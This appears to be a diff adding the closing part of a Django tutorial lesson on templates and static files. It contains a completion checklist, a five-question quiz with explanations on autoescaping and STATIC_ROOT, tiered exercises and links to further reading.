+  <p><strong>Definition of done.</strong></p>
+  <ul>
+    <li><code>/courses/</code> renders five cards inside the shared header and footer; view source shows the CSS link as <code>/static/css/app.css</code>.</li>
+    <li><code>/courses/CS340/</code> renders the detail template; an unknown code returns the 404 page when <code>DEBUG=False</code>.</li>
+    <li><code>/about/</code> extends the same base template and its nav link is active because it is a real route.</li>
+    <li><code>python manage.py findstatic css/app.css</code> finds exactly one file.</li>
+    <li>The commit contains no <code>staticfiles/</code> directory.</li>
+  </ul>
+</section>
+
+<section class="quiz" data-quiz="03">
+  <h2>Checkpoint</h2>
+  <p class="quiz__intro">Answer without scrolling back. Explanations appear once you choose.</p>
+
+  <div class="quiz__q" data-answer="c">
+    <p class="quiz__prompt"><span class="quiz__n">1</span> Where must <code>catalog/course_list.html</code> live for the app-directories loader to find it?</p>
+    <div class="quiz__opts">
+      <button type="button" class="quiz__opt" data-opt="a"><code>catalog/course_list.html</code></button>
+      <button type="button" class="quiz__opt" data-opt="b"><code>templates/catalog/course_list.html</code></button>
+      <button type="button" class="quiz__opt" data-opt="c"><code>catalog/templates/catalog/course_list.html</code></button>
+      <button type="button" class="quiz__opt" data-opt="d"><code>catalog/static/course_list.html</code></button>
+    </div>
+    <p class="quiz__explain">The loader searches each app's <code>templates/</code> directory, and the name passed to <code>render()</code> is the path inside it. Repeating the app name inside <code>templates/</code> namespaces the template so two apps cannot collide.</p>
+  </div>
+
+  <div class="quiz__q" data-answer="a">
+    <p class="quiz__prompt"><span class="quiz__n">2</span> <code>course.title</code> contains <code>&lt;b&gt;Data&lt;/b&gt;</code>. What does <code>{{ course.title }}</code> produce?</p>
+    <div class="quiz__opts">
+      <button type="button" class="quiz__opt" data-opt="a">Escaped text: the tags are visible characters, not markup</button>
+      <button type="button" class="quiz__opt" data-opt="b">Bold text, because the template engine trusts model fields</button>
+      <button type="button" class="quiz__opt" data-opt="c">A <code>TemplateSyntaxError</code></button>
+      <button type="button" class="quiz__opt" data-opt="d">Nothing, because angle brackets are stripped</button>
+    </div>
+    <p class="quiz__explain">Autoescaping converts <code>&lt;</code> to <code>&amp;lt;</code>, so the browser displays the tags instead of parsing them. Nothing is stripped — that would corrupt data — and no error is raised. Only <code>|safe</code> or <code>mark_safe()</code> turns the value back into markup.</p>
+  </div>
+
+  <div class="quiz__q" data-answer="d">
+    <p class="quiz__prompt"><span class="quiz__n">3</span> Why must <code>{% extends "base.html" %}</code> be the first tag in a child template?</p>
+    <div class="quiz__opts">
+      <button type="button" class="quiz__opt" data-opt="a">It is a performance optimisation</button>
+      <button type="button" class="quiz__opt" data-opt="b">Django requires every tag to appear in alphabetical order</button>
+      <button type="button" class="quiz__opt" data-opt="c">Otherwise the child's blocks are not registered</button>
+      <button type="button" class="quiz__opt" data-opt="d">The engine must know which template to render before it processes any output; anything before it raises <code>TemplateSyntaxError</code></button>
+    </div>
+    <p class="quiz__explain">The extends node replaces the whole render with the parent's tree, so the parser rejects content before it: <code>'extends' must be the first tag in the template.</code> Comments are tolerated above it; HTML is not.</p>
+  </div>
+
+  <div class="quiz__q" data-answer="b">
+    <p class="quiz__prompt"><span class="quiz__n">4</span> What is <code>STATIC_ROOT</code> for?</p>
+    <div class="quiz__opts">
+      <button type="button" class="quiz__opt" data-opt="a">The directory Django searches for CSS during development</button>
+      <button type="button" class="quiz__opt" data-opt="b">The directory <code>collectstatic</code> copies every static file into for deployment</button>
+      <button type="button" class="quiz__opt" data-opt="c">The URL prefix used by <code>{% static %}</code></button>
+      <button type="button" class="quiz__opt" data-opt="d">The directory for user-uploaded files</button>
+    </div>
+    <p class="quiz__explain"><code>STATIC_ROOT</code> is a build artefact directory: empty in git, filled by <code>collectstatic</code>, served by the web server or WhiteNoise. Development search paths are <code>STATICFILES_DIRS</code> plus each app's <code>static/</code>, and uploaded files belong in <code>MEDIA_ROOT</code>.</p>
+  </div>
+
+  <div class="quiz__q" data-answer="c">
+    <p class="quiz__prompt"><span class="quiz__n">5</span> A user's bio needs line breaks. Which fix is safe?</p>
+    <div class="quiz__opts">
+      <button type="button" class="quiz__opt" data-opt="a"><code>{{ bio|safe }}</code></button>
+      <button type="button" class="quiz__opt" data-opt="b"><code>{% autoescape off %}{{ bio }}{% endautoescape %}</code></button>
+      <button type="button" class="quiz__opt" data-opt="c"><code>{{ bio|linebreaks }}</code></button>
+      <button type="button" class="quiz__opt" data-opt="d"><code>{{ bio|striptags }}</code></button>
+    </div>
+    <p class="quiz__explain"><code>linebreaks</code> escapes the text first and then adds paragraph and break tags, so the formatting comes from Django while the content stays inert. <code>|safe</code> and <code>autoescape off</code> both make user HTML executable; <code>striptags</code> destroys legitimate angle brackets and is not a sanitiser.</p>
+  </div>
+</section>
+
+<section class="exercises">
+  <h2>Exercises</h2>
+
+  <div class="tier tier--warm">
+    <p class="tier__label">Warm-up <span>10–15 min</span></p>
+    <p>Change the catalogue heading to pluralise correctly for any count: one course must read "1 course", five must read "5 courses". Do it with the <code>pluralize</code> filter and no Python change. Then add the term start date to the context and format it as <code>12 Jan 2027</code>.</p>
+  </div>
+
+  <div class="tier tier--core">
+    <p class="tier__label">Core <span>30–45 min</span></p>
+    <p>Build a <code>catalog/templates/catalog/department.html</code> page reached at <code>/departments/&lt;name&gt;/</code>. It lists only that department's courses, shows a count, and renders an empty state when no courses match. Reuse <code>_course_card.html</code>. Then explain in <code>NOTES.md</code> why the filtering belongs in the view rather than in a template <code>{% if %}</code> inside the loop.</p>
+  </div>
+
+  <div class="tier tier--stretch">
+    <p class="tier__label">Stretch <span>1–2 h</span></p>
+    <p>Add a theme switch without JavaScript: two stylesheets, <code>app.css</code> and <code>app-dark.css</code>, chosen by a <code>theme</code> context variable, plus a link that sets it with a query parameter. Then write a short design note on why server-rendered theming is simpler to reason about but worse for perceived performance than a CSS <code>prefers-color-scheme</code> block — and pick one for the project with a stated reason.</p>
+  </div>
+</section>
+
+<section class="further">
+  <h2>Further reading</h2>
+  <ul>
+    <li><a href="https://docs.djangoproject.com/en/5.2/topics/templates/">Django docs — Templates</a> — the engine, loaders and inheritance in full.</li>
+    <li><a href="https://docs.djangoproject.com/en/5.2/ref/templates/builtins/">Built-in template tags and filters</a> — the list you will consult weekly.</li>
+    <li><a href="https://docs.djangoproject.com/en/5.2/howto/static-files/">How to manage static files</a> — <code>STATICFILES_DIRS</code>, <code>STATIC_ROOT</code> and deployment.</li>
+    <li><a href="https://docs.djangoproject.com/en/5.2/ref/templates/api/">Templates API</a> — <code>render_to_string</code>, contexts and context processors.</li>
+    <li><a href="https://developer.mozilla.org/en-US/docs/Glossary/Cross-site_scripting">MDN — Cross-site scripting</a> — what the escaping default prevents, with examples.</li>
+  </ul>
+</section>
+
+<footer class="lesson-foot">
+  <p>Self-check: you can explain every item under Learning objectives without notes.</p>
+  <button data-complete="03-templates-and-static-files">Mark chapter complete</button>
+</footer>
